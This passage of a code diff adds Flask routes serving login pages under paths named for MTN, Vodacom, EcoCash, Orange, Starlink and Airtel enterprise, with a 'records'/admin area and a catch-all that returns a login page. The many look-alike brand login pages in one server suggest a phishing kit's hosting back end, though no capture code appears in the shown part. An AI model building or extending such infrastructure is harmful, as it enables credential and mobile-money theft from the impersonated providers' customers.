+    return send_from_directory(MTN_DIR, filename)
+
+@app.route('/vodacom/')
+@app.route('/vodacom/login')
+def vodacom_page():
+    return send_from_directory(VODACOM_DIR, 'login.html')
+
+@app.route('/vodacom/<path:filename>')
+def vodacom_static(filename):
+    return send_from_directory(VODACOM_DIR, filename)
+
+@app.route('/ecocash/')
+@app.route('/ecocash/login')
+def ecocash_page():
+    return send_from_directory(ECOCASH_DIR, 'login.html')
+
+@app.route('/ecocash/<path:filename>')
+def ecocash_static(filename):
+    return send_from_directory(ECOCASH_DIR, filename)
+
+@app.route('/orange/')
+@app.route('/orange/login')
+def orange_page():
+    return send_from_directory(ORANGE_DIR, 'login.html')
+
+@app.route('/orange/<path:filename>')
+def orange_static(filename):
+    return send_from_directory(ORANGE_DIR, filename)
+
+@app.route('/starlink/')
+def starlink_index():
+    return send_from_directory(STARLINK_DIR, 'index.html')
+
+@app.route('/starlink/plans/')
+def starlink_plans():
+    return send_from_directory(STARLINK_DIR, 'plans.html')
+
+@app.route('/starlink/orders/')
+def starlink_orders():
+    return send_from_directory(STARLINK_DIR, 'orders.html')
+
+@app.route('/starlink/settings/')
+def starlink_settings():
+    return send_from_directory(STARLINK_DIR, 'settings.html')
+
+@app.route('/starlink/<path:filename>')
+def starlink_static(filename):
+    return send_from_directory(STARLINK_DIR, filename)
+
+# Legacy redirects
+@app.route('/dashboard')
+@app.route('/dashboard/')
+def dashboard_redirect():
+    return redirect('/starlink/')
+
+@app.route('/plans')
+@app.route('/plans/')
+def plans_redirect():
+    return redirect('/starlink/plans/')
+
+# ── Old static (enterprise.airtel.africa) ──
+# Admin static files (CSS, JS for records/admin pages)
+@app.route('/enterprise.airtel.africa/<path:filename>')
+def old_static(filename):
+    return send_from_directory(OLD_STATIC_DIR, filename)
+
+# ── Main routes ──
+@app.route('/')
+@app.route('/login')
+@app.route('/home')
+def index():
+    return send_from_directory(STATIC_DIR, 'login.html')
+
+# SPA fallback
+@app.errorhandler(404)
+def spa_fallback(e):
+    path = request.path
+    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/api')):
+        return 'Not found', 404
+    return send_from_directory(STATIC_DIR, 'login.html')
+
+# ── Run ──
+if __name__ == '__main__':
+    port = int(os.environ.get('PORT', 8080))
+    app.run(host='0.0.0.0', port=port, debug=False)
